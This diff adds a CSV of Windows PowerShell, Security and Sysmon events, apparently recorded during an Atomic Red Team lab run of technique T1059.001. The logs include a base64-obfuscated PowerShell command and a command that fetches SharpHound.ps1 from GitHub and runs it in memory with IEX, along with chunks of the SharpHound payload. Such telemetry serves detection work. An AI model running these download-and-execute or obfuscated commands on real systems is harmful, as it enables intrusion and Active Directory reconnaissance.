@@ -1,0 +1,339 @@
+﻿TimeGenerated,Source,EventID,Detail
+"Nov 27, 2026 2:46:31 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1):  (Get-Date).ToUniversalTime().ToString(""o"")  ScriptBlock ID: 125919fb-953a-4fd4-b1f5-cabefd706aaf Path: "
+"Nov 27, 2026 2:46:31 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): prompt  ScriptBlock ID: f702f200-5b61-440d-8e38-085eb5e027a3 Path: 
+"Nov 27, 2026 2:46:41 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:41 PM",Sysmon,1,"""C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe"" /c"
+"Nov 27, 2026 2:46:41 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): Invoke-AtomicTest T1059.001 -TestNumbers 17  ScriptBlock ID: efd6dce9-e53e-45eb-bb8d-7889d1d8ce99 Path: 
+"Nov 27, 2026 2:46:41 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:41 PM",Sysmon,1,"""C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe"" /ua /installsource core"
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Get-TargetInfo($Session) {     $tmpDir = ""$env:TEMP\""     $isElevated = $false     $targetHostn"
+"Nov 27, 2026 2:46:42 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:42 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:46:42 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:42 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): { $_.Trim() }  ScriptBlock ID: df70e3ae-4c5f-4f9c-8259-5f3e912dec7e Path: C:\AtomicRedTeam\invoke-atomic
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {                 if (Get-Module -name $_) {                     Write-Verbose ""Using Logger: $_""       "
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {                 &""$_\Start-ExecutionLog"" $startTime $ExecutionLogPath $executionHostname $executionUse"
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Start-ExecutionLog($startTime, $logPath, $targetHostname, $targetUser, $commandLine, $isWindows"
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): function Invoke-AtomicTestSingle ($AT) {              $AT = $AT.ToUpper()             $pathToYaml = Join
+"Nov 27, 2026 2:46:42 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): { Test-Path -Path $_ -Include '*.yaml', '*.yml' }  ScriptBlock ID: 736898f3-3e25-4c74-838b-14aa9b8d6b57 "
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):   ScriptBlock ID: 1ac109f6-c4ba-4769-b1ff-5e8ad944dcae Path: 
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):   ScriptBlock ID: 7b213974-4ad4-460d-94b0-b22d649edb99 Path: 
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): { $Regex.Matches($_) }  ScriptBlock ID: 64dff5f2-6561-4d85-ab69-abe477e50459 Path: C:\AtomicRedTeam\invo
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): { $_.Name -eq 'ArgName' }  ScriptBlock ID: ea3e64a3-7cd7-4df4-87b1-60c835e023e7 Path: C:\AtomicRedTeam\i
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {                     if ($InputArgumentNames -notcontains $_) {                         Write-Error ""$E"
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): {                     if ($InputArgumentNamesFromExecutor -notcontains $_) {                         # W
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Platform-IncludesCloud {             $cloud = ('office-365', 'azure-ad', 'google-workspace', 's"
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Write-KeyValue ($key, $value) {     Write-Host -ForegroundColor Cyan -NoNewline $key     $split"
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Merge-InputArgs($finalCommand, $test, $customInputArgs, $PathToAtomicsFolder) {     if (($null "
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): [String] ToString() {         return $this.name     }  ScriptBlock ID: cb9beab8-fd20-4e70-8429-577157d5f
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Get-InputArgs([hashtable]$ip, $customInputArgs, $PathToAtomicsFolder) {     $defaultArgs = @{ }"
+"Nov 27, 2026 2:46:43 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Invoke-ExecuteCommand ($finalCommand, $executor, $executionPlatform, $TimeoutSeconds, $session "
+"Nov 27, 2026 2:46:44 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:44 PM",Sysmon,1,"""cmd.exe"" /c powershell.exe -e  JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA=="
+"Nov 27, 2026 2:46:44 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:44 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:44 PM",Sysmon,1,powershell.exe  -e  JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==
+"Nov 27, 2026 2:46:44 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\__PSScriptPolicyTest_leudmluf.xk0.ps1
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): & (gcm ('ie{0}' -f 'x')) (""Wr""+""it""+""e-H""+""ost 'H""+""el""+""lo, fr""+""om P""+""ow""+""erS""+""h""+""ell!'"")  ScriptB"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): Write-Host 'Hello, from PowerShell!'  ScriptBlock ID: 4ced13c0-2aa2-4682-8f06-4ccf5fc08a05 Path: "
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): $global:?  ScriptBlock ID: ce5bb231-31da-4f4f-885e-bf719c254cb9 Path: 
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): {                     $x = $Event.SourceEventArgs.Data                     if (-not [String]::IsNullOrEm
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {                                 &""$_\Write-ExecutionLog"" $startTime $stopTime $AT $testCount $test.nam"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Write-ExecutionLog($startTime, $stopTime, $technique, $testNum, $testName, $testGuid, $testExec"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): function Get-PreferredIPAddress($isWindows) {     if ($isWindows) {         return (Get-NetIPAddress | W
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 5):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 5): SBoundParameters.ContainsKey('PreferredLifetime')) {           [object]$__cmdletization_value = ${Prefer
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 5): ; Value = $__cmdletization_defaultValue; IsValuePresent = $__cmdletization_defaultValueIsPresent}       
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (4 of 5): PipelineByPropertyName=$true)]     [Alias('ifAlias')]     [ValidateNotNull()]     [string[]]     ${Inter
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (5 of 5): tIPAddress' -Alias '*'           function Remove-NetIPAddress {     [CmdletBinding(DefaultParameterSetNa
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 4):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 4): lt')     }     if ($PSBoundParameters.ContainsKey('ForceArpNdWolPattern') -and (@('ByName') -contains $P
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 4): e; IsValuePresent = $__cmdletization_defaultValueIsPresent}           }           $__cmdletization_metho
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (4 of 4):   $__cmdletization_methodParameters.Add($__cmdletization_methodParameter)            [object]$__cmdletiz
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 4):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 4): ion_objectModelWrapper.ProcessRecord($__cmdletization_queryBuilder)             }         }         catc
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 4): hodParameter = [Microsoft.PowerShell.Cmdletization.MethodParameter]@{Name = 'SourceRoutingBehavior'; Par
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (4 of 4): on_queryBuilder, $__cmdletization_methodInvocationInfo, $__cmdletization_PassThru)             }        "
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 3):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 3): PassThru})      DynamicParam {         try          {             if (-not $__cmdletization_exceptionHas
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 3): ('MaxTemporaryValidLifetime')) {             [object]$__cmdletization_value = ${MaxTemporaryValidLifetim
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 4):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 4): ameter)          [object]$__cmdletization_defaultValue = $null         [object]$__cmdletization_defaultV
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 4): letization_exceptionHasBeenThrown)             {                 $__cmdletization_objectModelWrapper.End
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (4 of 4):     throw         }     }               Process {         try          {             if (-not $__cmdleti
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 2):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 2): letization.MethodParameter]@{Name = 'Chimney'; ParameterType = 'Microsoft.PowerShell.Cmdletization.Gener
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 4):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 4): rShell.Cmdletization.MethodParameter]@{Name = 'DestinationPrefix'; ParameterType = 'System.String'; Bind
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 4): owerShell.Core\Export-ModuleMember -Function 'Find-NetRoute' -Alias '*'           function Get-NetRoute 
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (4 of 4): ization.MethodParameter]]::new()     switch -exact ($PSCmdlet.ParameterSetName) {          { @('ByName',"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 3):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (2 of 3): 'ByName')]     [Parameter(ParameterSetName='InputObject (cdxml)')]     [Microsoft.PowerShell.Cmdletizati
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (3 of 3): .ContainsKey('AutomaticUseCustom')) {             [object]$__cmdletization_value = ${AutomaticUseCustom}
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 3):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (2 of 3):    [string[]]     ${SettingName},      [Parameter(ParameterSetName='ByName')]     [ValidateNotNull()]   "
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (3 of 3): etization_queryBuilder.FilterByAssociatedInstance(${AssociatedTCPSetting}, 'MSFT_NetTransportFilterTCPSe"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1):  #requires -version 3.0  try { Microsoft.PowerShell.Core\Set-StrictMode -Off } catch { }  $script:MyModu
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function __cmdletization_BindCommonParameters {     param(         $__cmdletization_objectModelWrapper, "
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): { $_.PrefixOrigin -ne ""WellKnown"" }  ScriptBlock ID: b068143b-6812-4fd3-8ad8-98b73b7a8083 Path: C:\Atomi"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {                 &""$_\Stop-ExecutionLog"" $startTime $ExecutionLogPath $executionHostname $executionUser"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): function Stop-ExecutionLog($startTime, $logPath, $targetHostname, $targetUser, $isWindows) {  }  ScriptB"
+"Nov 27, 2026 2:46:44 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): prompt  ScriptBlock ID: 4f1f3651-ea81-454a-993f-455c69cf51ee Path: 
+"Nov 27, 2026 2:46:50 PM",PowerShell,4104,Creating Scriptblock text (1 of 1): Invoke-AtomicTest T1059.001 -TestNumbers 3 Invoke-AtomicTest T1059.001 -TestNumbers 3 -Cleanup  ScriptBl
+"Nov 27, 2026 2:46:50 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:50 PM",Sysmon,1,"""C:\Windows\system32\HOSTNAME.EXE"""
+"Nov 27, 2026 2:46:50 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:50 PM",Sysmon,1,"""C:\Windows\system32\whoami.exe"""
+"Nov 27, 2026 2:46:51 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:51 PM",Sysmon,1,"""powershell.exe"" & {write-host \""""Remote download of SharpHound.ps1 into memory, followed by execution of the script\"""" -ForegroundColor Cyan IEX (New-Object Net.Webclient).DownloadString('https://raw.githubusercontent.com/BloodHoundAD/BloodHound/804503962b6dc554ad7d324cfa7f2b4a566a14e2/Ingestors/SharpHound.ps1'); Invoke-BloodHound -OutputDirectory $env:Temp Start-Sleep 5}"
+"Nov 27, 2026 2:46:51 PM",Security,4688,4688 4688 - A new process has been created.
+"Nov 27, 2026 2:46:51 PM",Sysmon,11,C:\Users\labadmin\AppData\Local\Temp\2\__PSScriptPolicyTest_f0m5fv22.xxm.ps1
+"Nov 27, 2026 2:46:51 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): & {write-host ""Remote download of SharpHound.ps1 into memory, followed by execution of the script"" -Fore"
+"Nov 27, 2026 2:46:51 PM",PowerShell,4104,"Creating Scriptblock text (1 of 1): {write-host ""Remote download of SharpHound.ps1 into memory, followed by execution of the script"" -Foregr"
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (1 of 68): function Invoke-BloodHound{     <#     .SYNOPSIS          Runs the BloodHound C# Ingestor using reflect
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (2 of 68): tw54AMBvMvhvB9wH4GUM5nQb3BPgGgYnOOAuAI9jcG8H3BnggQwe7YBTAc6in2DpNAKzZRql6Au6JzJyrQdpY+ROD1LLyAuENCjkX0E
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (3 of 68): 700Lte0buO6V3v0NtF0rt+OHoH2ncjKXr3SHp8B9fdit5dTO9uh96u6o6kgH0HF58JCGtPq/IqTc0792Xuh5ZrIflbGySwEMBlefdyz
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (4 of 68): AghT8e1KmBeIAGcC/JBF68kHEeqZAC0g6smFwv1Z4CC9KyqeX/6tUMH/XGgd7r8rFOwRhiWCHWNA6iuhYwViG1iQUyfHUPxsozHM4Lo
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (5 of 68): /7XPo0iLO1aZC1qSO97JdaW54/Ns59QHG4uDL03ZtY+SRv5nhHQ1+bsP3ZV3MvCEsz4bV6N90NN7mUKMqwl+TKqUPIDhS/++Heykfrm
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (6 of 68): fsmGcCwM4TgYwleaJ/icq1V4BI2x1TjHtWnU6NR6x9t6HFW2bml5avU43jHh2ViLe0IpKuGdgPqGL0W5a8rWzaho+Vy5kSXZE1VsZQf
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (7 of 68): rk+h4cNQ1GQL2JqZuu6n3g1kbuvNmIlzIcuZ8aHsn53lO53kNDPzH0t+4p2/VYYj5GRjx/Y/7DXyTRUzxbHT63Cfed7Hmiat9t//61I
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (8 of 68): X3MNvFXeGsFeLri3bbi163S3fMRtHbPL26msYLjl3MqHtO1YjsryjpGB2/S4b1RXXJiHILFnEoDc8yU8gSFizspzdEWOEIUjrSTtZPF
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (9 of 68): VPDH1xW3OHNh7KUE7EqdTu8RJHKs6et9EA7o0/1L16McIfvPrx6Y2X0rZrbzlT0dHKDtFUdgkgNZZvb7/etPVL35B+bWizXsLpOOMMi
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (10 of 68): qgUNy4i8Hg2TN2EP4B0Z83QPJQkj0wl6cvLtdyk9JqarJq3zzV6jAnoyhlGid2Q0W9+whyI9O8LpIp1xpVrlgsC0W81YR0uikg8S2G
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (11 of 68): 85hwUs1lT3PIygvvgOKtoGM9DWBDjcbFyShmEIj2yQHCFR7ScQr5d/QZdT30BXqLUrqKkO9SlyZbe6KKwPna4y8z5NXavElF0erdFi
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (12 of 68): qkPnQ/1rhnhrp7DLHBstyigvR5t6g6HSFkPLdIy9h9/n64KTpGU/zmczjdcpAFOm0yVEf5wDSfQIYqGYY7QVAsfjymM3AYFkHZU9hz
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (13 of 68): CsHuuCSVA8GlzD1YkB1lYahNuNVpoOWmuMIN7AL1Rr82AduZ+uLHMJSuXUiW/ZHPVQcpFD5CS0/GE+UhBYkvwQ+SjTCslbYbvb2L5M
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (14 of 68): +9vPXFM45yNbpS2fxCX5T/rTCcHt8pwhndOg/GbUT6pcvDbiE8RhlYzBD0MJtgTgiPW34t4C3lTkva1vPHPB9oZPrgD1BH8zekFx+6
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (15 of 68): Saf2E3Gva5d8xTslri1hRGEEvVg8PgFVFzKLN0pB6okVAVUImo+EU8UuKmi++DAcH/EbI/mBpuGv2WJ+kfqusBAps3rb7X1gWsfyLY
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (16 of 68): QavmPQOf0EJN7QYeDUqNTNtEbcfKbydePZqg2++kuoCGZG1wVUAw3ddQ0nPsgeZZTwNZi9eudr4RxEKYWIq8vswrwRnmWLH73D3TQ9
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (17 of 68): MqwWeIKue9UTnhx2gS7Ent7MMEFlL1XkldrK38M5WaURzNcBiXhG9NtDguscEZm6Qrw1oAzxG4QuVvU0KvfS8774nQcfRiM1sZEsGf
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (18 of 68): G6MzBUji4Zq+spJXmnmwCR8FHhhJldND/9yGz8YZ7GnCwCRPt44f4aLOmEVC85e4RFCCRqeLMFBh4AQ+ncbgBMUGdQjEDXfr3uhTEt
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (19 of 68): SuK9Vbyk7ncCXX62+B3DzjC+2Jdh9nlNqdXQEH3yaNwvg3Zrko6VTvIuD3i9ZqqHRBcqw5Dim1OuI+J+X8WSefM19yTCLZQjyxLLc8
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (20 of 68): 7vwK7pjDBrz9XLzxQ48PgFdxCAPUN+jf4maJZZaC65IBM8pK4t24pVhv7QDQUkkBlILyxIMqHRho0RAHHoNFXWImiu7JPMhKzRL7h4
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (21 of 68): i06VNIF6aZ9IbplTtgBmm7cm50iN7tsbg1h38M9EBOOnPuE2M610au9FTdKmDC3e6u0If6xcvI93BXpPXIUqi1+Kh8BiGIoQ77VDnO
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (22 of 68): k9EFJiVA/JwBsR9PHvlVtRQo+aqbNnwuIOublb9DwvmdoW/gxJUoU84ouLwmfszfBbeo4vNqXpkK4lQZNWTQDUdom8Piu/8xT0S5Tx
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (23 of 68): TjutEdmqInHK3nitRMjVFw1ptB6sUg2kBWg9pEZ7RJ/pwUi3bLWduWUkTnKy11kVCSa0D6JCR/S2KQao+SMHCshlEYToVPTKTUScRt
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (24 of 68): hCmFah3I/CFT++bBm4JHaQ/oNEuZDVdixo6DK7HZhnDBsfxd83oz14K/Pnqy42aZS18FBnXmdAL/V3d6ndJA/bt3xWa46KlnpRTA1+
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (25 of 68): NMx0BaaC0ubTrBV+BJUE1aCP1Renra6bA15MpO1FcwKfu8LIR6UvWqNMr2uL/8EYgU1XdeCiB+3bAEf5mDkUX9qKiHCx41sDbBWRg5
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (26 of 68): bL3xcYfYQ8ulv2EMQ45VxbnlWXB0sAG5p1JbMsxCisZXIlyAypyNAOcI3NPiuS+ABZl1LkGFm7RUYPzgJILThQrawEwbsDsOEBPtLT
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (27 of 68): 8LJdyVqFIDdhW5HSrFDDooIqJdDt/8XhqmFMf0VqtQ2zKHc8VawrAYrhIH3aViGDSudM11LiexYYIgAWobu37lyoohzGQVnl2JZ5vx
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (28 of 68): bowLEix+VJTOsHd+5NyKnE2f9FfyARlx5XWZgrwmWZLevaMpgnuvhJFtlaF1ZNcAVSRFWb+Yzcmn4G1JmfsEnwocUllfdD7fM6mT95
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (29 of 68): Ye4/JDz84a0d16+ZEez2wxR9t7QKqIrqTQnlllrQmLdBYPJ09wwNSMxrIJf4mbAapJ0dDmUU/sEM0iyjUXI80RgFYHJErx5FC9+nwo
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (30 of 68): PFo2p/uM1OG3pA7/QerwH8Uu/JOvLr8pdfkNqstvenV5f67Lb9auy5t1Fh7395MXCd+3he87wvdvPn5/FX5/IX5/9fgtZX5/rc3vMs
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (31 of 68): /Z1Jn2nf2e+u0zZ15wxV8vXjkU8wwv9N3eG95b7Nq6sku7hj1Cu3LKKKfyZbdQtqAoiHOUFOHs6OxgFZeyS8jhqA5Qftllvu/AGjaX
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (32 of 68): EabwVTY3jLpPdT4xxTL2CY5xrhG8DbqeYSeFhG/m8yd+6ePFTQFXIcAOsxgtR0uIKSFvtPkx5ZwZXKd4WyvxB+KbeqgOWACVyqXNXJ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (33 of 68): KUiPmRniaxOzMFFn5KUWe34Ex2VMIJLr4/jUM+A3tSyLgCH2e64ec2uwrphxraijo9zRjPvglbq0nAZXEMAbPhZ2WKfCiPvMlwcYyQ
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (34 of 68): Pr0Y7kPtXLw7t9L1CVrbDnqf7ennVExLgmYA3QHQrwKK2YArysu4h88Kp+Bhh9PpUdwCm9YTAHDCtQGYLNGKk63wbYe/B39tqgss+E
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (35 of 68): LvlOr13/sv+733j97vvTfe7xW69Nqo/d766HtBGWrxsN+RybQMdOqOkZ25hQMoIs135uFCnTn0XTsjrVj74gHJwaAo9HfTYhjEOX5f
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (36 of 68): aX7jHCefakdivfkofpliniPP7D7MJgpWxUnUPg2dPm2JAwstFr96YxuJOBuwqNe77t3Q5ch7t2ZYTVAvzIns7de2OVXessX7jjQp0H
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (37 of 68): Saje/5icq54TLVx1fRT8szp/zuexPPhmrTpcs7c9YRUy6MabEDk/zMnC5Pkj2Dq4S8E5wHyuhxkMnLWAer/obzXZjjnc/9/wTMs/XB
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (38 of 68): wSaiYtjHqBsqB3T239833F4bbzh6oM+IxIQ+FVndoU8Ldq7pHflZjk3I5DqsqQZi2VlOHVULYoIBcQKI40A8PybwY6IokMgBDz/G8K
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (39 of 68): 3xAdzO/ppsxkM+Mp9spom0mZbcZiCjkF702dJjxQdreXyQNxkm7r1yG3Mrbkj53JBaSUPSPYFtaEjNPfi4gzAkPVhAhpRPhjRVVOeV
+"Nov 27, 2026 2:46:52 PM",PowerShell,4104,Creating Scriptblock text (40 of 68): YmYwZ2XYi96wSoVVl/LPHAqKp2EFCqu2yMsKzEGPmQ1m4rWN9dpkmmTG1aeOcwp4KpPmC0+g4ZJdpcIiRmqpftvAXAgtzVsGyTb8dx
